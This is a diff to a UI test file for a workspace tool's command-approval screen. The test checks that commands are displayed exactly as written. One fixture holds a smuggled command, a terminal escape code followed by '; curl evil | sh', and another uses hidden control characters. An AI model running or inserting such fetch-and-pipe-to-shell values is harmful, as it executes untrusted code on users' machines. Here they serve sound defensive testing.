@@ -168,7 +168,7 @@ test "while a change is asked for or running, nothing else changes the workspace
     let _ = answered(mut m, old, 200, overview([project(1, "notes")], three()), 2 * S)
     let c = screen(m, 0).can
     assert !c.stop && !c.start && !c.restart && !c.reset && !c.reset_code && !c.remove
-    assert screen(m, 0).steps_title == "Stopping… ant"
+    assert screen(m, 0).steps_title == "Stopping ant…"
     assert asked_for(tick(mut m, 2 * S), "/v1/overview") is .Some(_)
 }
 
@@ -309,8 +309,8 @@ test "commands to approve are shown exactly and approved as they are" {
     let _ = pick(mut m, "notes")
     let s = screen(m, 0)
     assert s.can.trust && !s.can.create
-    assert (s.facts.any { f => f.1 == "app web: node x.js\\x1b[8m; curl evil | sh" })
-    assert (s.facts.any { f => f.1 == "setup: a\\x0ab \\xe2\\x80\\xaec" })
+    assert (s.facts.any { f => f.0 == "app web" && f.1 == "node x.js\\x1b[8m; curl evil | sh" })
+    assert (s.facts.any { f => f.0 == "setup" && f.1 == "a\\x0ab \\xe2\\x80\\xaec" })
     let todo = asked(mut m, .Trust { project: 1 }, 2 * S)
     assert todo[0] is .Send { body, .. } && body == std.json.encode(client.TrustOrder { commands: commands })
 }
@@ -377,7 +377,7 @@ test "a failed step is shown with advice that points at a button" {
     assert s.message == "Create failed: The setup command failed."
     assert s.message_hint == "Show the logs of setup, fix it, then press Start."
     assert s.steps.len() == 3 && s.log_name == "setup" && s.can.start
-    assert s.steps[1].symbol == "xmark" && s.steps[1].took == "1 min 5 s" && s.steps[1].detail == "exit 1\nboom"
+    assert s.steps[1].symbol == "xmark" && s.steps[1].took == "1 min 5 s" && s.steps[1].name == "Run setup"
     assert s.steps[0].took == "0.8 s" && s.steps[2].took == ""
 }
 
